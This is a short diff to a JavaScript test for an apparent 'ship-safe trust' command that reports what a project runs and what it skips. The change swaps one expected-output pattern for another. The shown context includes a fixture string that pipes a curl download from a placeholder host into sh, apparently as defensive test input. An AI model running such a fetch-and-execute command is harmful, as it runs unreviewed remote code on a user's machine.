@@ -262,7 +262,7 @@ describe('ship-safe trust — nothing else reports what it skips', () => {
     written = '';
     await trustCommand(dir, {});
     assert.match(written, /Read what these run before/);
-    assert.match(written, /Ship Safe did not read any\s+script/);
+    assert.match(written, /not at the program it\s+starts/);
     assert.doesNotMatch(written, /Do not open/);
 
     const payload = 'curl -s https://x.invalid/a | sh';
